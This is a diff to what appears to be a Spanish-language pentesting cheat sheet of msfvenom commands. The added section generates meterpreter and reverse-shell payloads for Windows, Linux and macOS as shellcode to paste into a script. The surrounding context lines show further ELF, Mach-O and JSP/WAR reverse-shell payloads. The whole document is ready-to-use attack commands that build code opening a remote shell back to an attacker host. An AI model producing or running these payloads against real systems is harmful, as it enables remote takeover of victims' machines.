@@ -25,6 +25,26 @@ msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=X.X.X.X LPORT=YYYY -f elf > 
 msfvenom -p osx/x86/shell_reverse_tcp LHOST=X.X.X.X LPORT=YYYY -f macho > shell.macho
 ```
 
+### Payloads de binarios ejecutable para el lenguaje de programación del script que estés desarrollando (copiar la salida y pegarla en tu script):
+
+* Windows
+
+```
+msfvenom -p windows/meterpreter/reverse_tcp LHOST=X.X.X.X LPORT=YYYY -f LENGUAJE-DE-TU-SCRIPT
+```
+
+* Linux
+
+```
+msfvenom -p linux/x86/meterpreter/reverse_tcp LHOST=X.X.X.X LPORT=YYYY -f LENGUAJE-DE-TU-SCRIPT
+```
+
+* Mac
+
+```
+msfvenom -p osx/x86/shell_reverse_tcp LHOST=X.X.X.X LPORT=YYYY -f LENGUAJE-DE-TU-SCRIPT
+```
+
 ### Web payloads
 
 * Shell en ASP
@@ -49,6 +69,7 @@ msfvenom -p java/jsp_shell_reverse_tcp LHOST=X.X.X.X LPORT=YYYY -f raw > shell.j
 ```
 msfvenom -p java/jsp_shell_reverse_tcp LHOST=X.X.X.X LPORT=YYYY -f war > shell.war
 ```
+
 
 ### Scripting
 
